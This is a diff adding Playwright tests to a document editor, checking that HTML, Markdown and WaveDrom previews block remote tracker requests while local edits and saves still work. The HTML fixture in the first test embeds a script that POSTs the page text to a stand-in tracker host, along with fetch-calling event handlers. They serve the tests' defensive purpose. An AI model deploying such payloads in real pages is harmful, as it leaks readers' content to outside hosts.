@@ -85,6 +85,117 @@ test('upstream kitchen-sink DOCX fixture retains untouched ZIP parts after a bro
   )
 })
 
+test('HTML blocks tracker images, authored fetch and event handlers while its trusted inspector works', async ({
+  page,
+}) => {
+  const requests: string[] = []
+  await page.route('https://gladoffice-tracker.invalid/**', (route) => {
+    requests.push(route.request().url())
+    return route.abort()
+  })
+  // Match the production parent's script policy after Vite's test-only bootstrap has run.
+  await page.evaluate(() => {
+    const policy = document.createElement('meta')
+    policy.httpEquiv = 'Content-Security-Policy'
+    policy.content =
+      "script-src 'self' 'wasm-unsafe-eval'; connect-src 'self' https:; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob: https:"
+    document.head.append(policy)
+  })
+  const source =
+    '<!doctype html><html><head><meta http-equiv="refresh" content="0;url=https://gladoffice-tracker.invalid/refresh"><style>body{background-image:url(https://gladoffice-tracker.invalid/css)}</style></head><body><h1 onclick="fetch(\'https://gladoffice-tracker.invalid/event\')">Offline heading</h1><img src="https://gladoffice-tracker.invalid/pixel" onerror="fetch(\'https://gladoffice-tracker.invalid/error\')"><script nonce="attacker">fetch("https://gladoffice-tracker.invalid/fetch",{method:"POST",body:document.body.innerText})</script><a href="https://gladoffice-tracker.invalid/link">Tracking link</a></body></html>'
+  await page.evaluate((text) => window.harness.open('html', text), source)
+  const preview = page.frameLocator('.preview-frame')
+  await expect(preview.locator('h1')).toHaveText('Offline heading')
+  await expect(preview.locator('style[data-gx-inspector]')).toHaveCount(1)
+  expect((await page.evaluate(() => window.harness.save())).text).toBe(source)
+  await preview.locator('h1').dblclick()
+  await expect(preview.locator('h1')).toHaveAttribute('contenteditable', 'plaintext-only')
+  await preview.locator('h1').press('End')
+  await preview.locator('h1').pressSequentially(' edited locally')
+  await preview.locator('h1').press('Escape')
+  await page.getByRole('tab', { name: 'Source', exact: true }).click()
+  await expect(page.locator('.cm-content')).toContainText('edited locally')
+  expect((await page.evaluate(() => window.harness.save())).text).toContain('edited locally')
+  expect(requests).toEqual([])
+})
+
+test('Markdown remote images use local placeholders without rewriting saved URLs', async ({
+  page,
+}) => {
+  const requests: string[] = []
+  await page.route('https://gladoffice-tracker.invalid/**', (route) => {
+    requests.push(route.request().url())
+    return route.abort()
+  })
+  const source =
+    '# Private note\n\n![tracker](https://gladoffice-tracker.invalid/pixel?secret=fixture)\n'
+  await page.evaluate((text) => window.harness.open('markdown', text), source)
+  const image = page.locator('.tiptap img[data-gladoffice-blocked-remote]')
+  await expect(image).toHaveCount(1)
+  await expect(image).toHaveAttribute('src', /^data:image\/svg\+xml,/)
+  expect((await page.evaluate(() => window.harness.save())).text).toBe(source)
+  expect(requests).toEqual([])
+})
+
+test('browser WaveDrom rendering is passive and does not require unsafe eval', async ({ page }) => {
+  const requests: string[] = []
+  await page.route('https://gladoffice-tracker.invalid/**', (route) => {
+    requests.push(route.request().url())
+    return route.abort()
+  })
+  await page.evaluate(() => {
+    const policy = document.createElement('meta')
+    policy.httpEquiv = 'Content-Security-Policy'
+    policy.content =
+      "script-src 'self' 'wasm-unsafe-eval'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob: https:"
+    document.head.append(policy)
+  })
+  const source =
+    '```wavedrom\n{ signal: [{ name: ["image", {href: "https://gladoffice-tracker.invalid/diagram"}], wave: "p..." }] }\n```\n'
+  await page.evaluate((text) => window.harness.open('markdown', text), source)
+  await expect(page.locator('.md-diagram-preview img')).toBeVisible()
+  await expect(page.locator('.md-diagram-preview svg')).toHaveCount(0)
+  expect((await page.evaluate(() => window.harness.save())).text).toBe(source)
+  expect(requests).toEqual([])
+})
+
+test('shell theme and completed saves do not reset Markdown content or suppress later dirty edits', async ({
+  page,
+}) => {
+  await page.evaluate(() => window.harness.open('markdown', '# Theme check\n\nEditable text.\n'))
+  const paragraph = page.locator('.tiptap p').first()
+  await paragraph.click()
+  await page.keyboard.press('End')
+  await page.keyboard.type(' First edit')
+  const first = await page.evaluate(() => window.harness.save())
+  await page.evaluate((bytes) => {
+    window.dispatchEvent(
+      new CustomEvent('gladoffice-save-complete', {
+        detail: {
+          clean: true,
+          file: {
+            id: 'browser-contract-file',
+            name: 'Renamed.md',
+            bytes: new Uint8Array(bytes),
+            mimeType: 'text/markdown',
+            lastModified: 100,
+          },
+        },
+      }),
+    )
+    document.body.tabIndex = -1
+    document.body.focus()
+    window.dispatchEvent(new CustomEvent('gladoffice-theme-changed', { detail: { theme: 'dark' } }))
+  }, first.bytes)
+  await expect(page.locator('html')).toHaveAttribute('data-theme', 'dark')
+  await paragraph.click()
+  await page.keyboard.press('End')
+  await page.keyboard.type(' Second edit')
+  const saved = await page.evaluate(() => window.harness.save())
+  expect(saved.text).toContain('First edit Second edit')
+  expect(await page.evaluate(() => window.harness.dirty.at(-1))).toBe(true)
+})
+
 declare global {
   interface Window {
     harness: {
